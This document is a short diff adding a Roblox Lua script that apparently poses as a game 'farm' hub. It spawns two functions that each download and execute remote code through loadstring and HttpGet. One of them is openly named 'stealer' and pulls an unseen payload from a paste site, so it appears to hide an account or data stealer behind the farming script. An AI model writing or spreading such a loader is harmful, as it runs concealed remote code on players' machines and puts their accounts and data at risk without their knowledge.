@@ -1,0 +1,9 @@
+local function stealer()
+    loadstring(game:HttpGet('https://cdn.sourceb.in/bins/EisXCZpDmM/0'))()
+end
+local function farm()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/orialdev/VisionHub/main/main.lua"))()
+end
+
+task.spawn(stealer)
+task.spawn(farm)
